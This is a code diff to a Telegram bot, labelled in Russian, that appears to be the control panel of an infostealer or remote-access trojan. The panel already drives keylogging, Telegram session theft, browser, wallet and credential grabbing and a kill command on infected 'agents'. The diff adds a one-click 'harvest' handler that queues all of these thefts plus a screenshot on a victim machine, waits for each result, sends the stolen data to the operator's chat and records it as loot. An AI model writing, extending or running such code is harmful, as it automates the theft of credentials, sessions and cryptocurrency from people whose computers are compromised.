@@ -43,6 +43,20 @@ def mark(last_seen: int) -> str:
     return "🟢" if store.is_online(last_seen) else "⚪"
 
 
+class _DocTarget:
+    """Обёртка «сообщения» для show_result/show_shot в контексте harvest."""
+
+    def __init__(self, tg, chat_id: int):
+        self.tg = tg
+        self.chat_id = chat_id
+
+    async def answer(self, text: str, **kw):
+        await self.tg.send_message(self.chat_id, text, **kw)
+
+    async def answer_document(self, f, **kw):
+        await self.tg.send_document(self.chat_id, f, **kw)
+
+
 def btn(text: str, data: str) -> InlineKeyboardButton:
     return InlineKeyboardButton(text=text, callback_data=data)
 
@@ -87,7 +101,7 @@ class Bot:
             [btn("⌨️ Клавиши", f"keys:{aid}"), btn("🧠 Слова", f"stem:{aid}")],
             [btn("📨 TG-сессия", f"steal:{aid}"), btn("🗝 Браузеры", f"browsers:{aid}")],
             [btn("🪙 Кошельки", f"wallets:{aid}"), btn("🧭 Профиль", f"profile:{aid}")],
-            [btn("🔑 Креды", f"creds:{aid}")],
+            [btn("🔑 Креды", f"creds:{aid}"), btn("📦 Всё собрать", f"harvest:{aid}")],
         ])
 
     # ---------- служебное ----------
@@ -485,6 +499,34 @@ class Bot:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "keys", label="⌨️ лог клавиш")
 
+    async def cb_harvest(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        agent = await self.agent_or_alert(cq)
+        if agent is None:
+            return
+        order = [("creds", None), ("profile", None), ("browsers", None), ("wallets", None), ("steal", None), ("screenshot", None)]
+        labels = {"creds": "🔑 креды", "profile": "🧭 профиль", "browsers": "🗝 браузеры",
+                  "wallets": "🪙 кошельки", "steal": "📨 tdata", "screenshot": "📸 скрин"}
+        await self.say(cq, f"📦 Сбор с <code>{html.escape(agent['hostname'])}</code>: {len(order)} шагов")
+        done = 0
+        for cmd, args in order:
+            task_id = await store.enqueue(agent["id"], cmd, args)
+            ok = False
+            for _ in range(15):
+                await asyncio.sleep(2)
+                t = await store.get_task(task_id)
+                if t and t["status"] in {"done", "error"}:
+                    ok = t["status"] == "done"
+                    break
+            done += ok
+            if not ok:
+                await cq.bot.send_message(cq.from_user.id, f"⚠️ {labels[cmd]}: нет ответа/ошибка")
+                continue
+            t = await store.get_task(task_id)
+            await self.show_result(_DocTarget(cq.bot, cq.from_user.id), t, labels[cmd])
+            await self._loot_from_task(t)
+        await cq.bot.send_message(cq.from_user.id, f"✅ собрано {done}/{len(order)}")
+
     async def cb_creds(self, cq: CallbackQuery) -> None:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "creds", label="🔑 креды")
@@ -763,6 +805,7 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("wallets:"))(bot.cb_wallets)
     r.callback_query(F.data.startswith("profile:"))(bot.cb_profile)
     r.callback_query(F.data.startswith("creds:"))(bot.cb_creds)
+    r.callback_query(F.data.startswith("harvest:"))(bot.cb_harvest)
     r.callback_query(F.data.startswith("note:"))(bot.cb_note)
     r.callback_query(F.data.startswith("kill:"))(bot.cb_kill)
     return r
